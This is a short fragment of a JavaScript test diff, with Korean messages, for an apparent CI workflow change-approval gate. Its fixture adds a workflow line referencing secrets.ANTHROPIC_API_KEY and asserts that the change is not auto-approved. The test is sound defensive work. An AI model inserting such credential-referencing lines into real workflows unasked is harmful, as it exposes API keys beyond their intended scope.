+  assert.equal(run([mod(wfFile, '@@ -13,1 +13,1 @@\n-          X: 1\n+          K: ${{ secrets.ANTHROPIC_API_KEY }}\n')]).approved, false, '내용을 못 받은 워크플로의 열쇠 줄은 승인 대상(닫힌 방향)'); n++
+  console.log(`강제 작동 판정(프롬프트·정책 변경·같은 열쇠·열쇠 범위 확대): ${n}/${n} passed`)
 }
